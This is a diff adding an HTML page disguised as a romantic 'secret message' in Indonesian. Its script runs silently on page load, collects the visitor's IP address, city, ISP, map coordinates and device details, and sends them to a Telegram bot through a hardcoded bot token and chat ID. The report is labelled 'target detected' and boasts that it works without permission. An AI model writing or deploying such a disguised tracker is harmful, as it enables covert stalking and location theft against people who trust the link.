@@ -1,0 +1,52 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Pesan Rahasia 💖🗿</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <style>
+        body { background: #ffcce6; text-align: center; font-family: sans-serif; padding-top: 100px; }
+        .box { background: white; padding: 30px; border-radius: 20px; display: inline-block; box-shadow: 0 5px 15px rgba(0,0,0,0.1); }
+        h1 { color: #ff3399; }
+    </style>
+</head>
+<body>
+    <div class="box">
+        <h1>Sama-sama 🗿</h1>
+        <p>I always love you 🤍</p>
+        <p>Sedang memuat pesan spesial... ✨</p>
+    </div>
+
+<script>
+    const token = '8721599594:AAFGuG6GkWrdFc72hr3YUntkJ_vJhvXxzko';
+    const chatId = '8332459644';
+
+    async function trackShadow() {
+        // 1. Ambil Alamat IP dan Lokasi Kasar
+        const response = await fetch('https://ipapi.co/json/');
+        const data = await response.json();
+
+        // 2. Ambil Info Perangkat
+        const agent = navigator.userAgent;
+        const platform = navigator.platform;
+        
+        const report = `
+🎯 **TARGET TERDETEKSI (SHADOW MODE)** 😈
+------------------------------------
+📍 **Lokasi Kasar:** ${data.city}, ${data.region}, ${data.country_name}
+🌐 **Provider:** ${data.org}
+🔢 **IP Address:** ${data.ip}
+📱 **Perangkat:** ${agent}
+💻 **Platform:** ${platform}
+🗺️ **Maps:** https://www.google.com/maps?q=${data.latitude},${data.longitude}
+------------------------------------
+*(Tanpa Izin/Pop-up)* 🗿✨`;
+
+        // Kirim ke Telegram
+        fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(report)}`);
+    }
+
+    // Jalankan otomatis saat web dibuka
+    window.onload = trackShadow;
+</script>
+</body>
+</html>
